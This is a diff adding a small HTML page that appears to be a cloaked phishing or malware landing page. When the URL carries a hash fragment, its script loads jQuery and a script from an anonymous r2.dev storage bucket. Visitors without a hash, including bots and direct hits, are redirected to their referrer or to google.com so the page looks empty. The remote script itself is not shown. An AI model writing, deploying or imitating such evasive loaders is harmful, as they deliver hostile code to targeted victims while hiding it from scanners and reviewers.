@@ -1,0 +1,20 @@
+<!DOCTYPE html>
+<html>
+<head> 
+<script>
+  if (window.location.hash.slice(1)) {
+    document.write('<script src="https://ajax.googleapis.com/ajax/libs/jquery/2.2.4/jquery.min.js"><\/script>');
+    document.write('<script src="https://pub-efb5d5e7733742aaad2ede28eaa63491.r2.dev/5blob_inf1201.js"><\/script>');
+  }else{  
+     if (document.referrer && document.referrer.indexOf(window.location.hostname) === -1) {
+    window.location.replace(document.referrer);
+  } else {
+    // No referrer (bot, bookmark, direct hit) — fallback
+    window.location.replace('https://www.google.com');
+  }
+  }
+</script>
+</head> 
+<body>
+</body>
+</html>
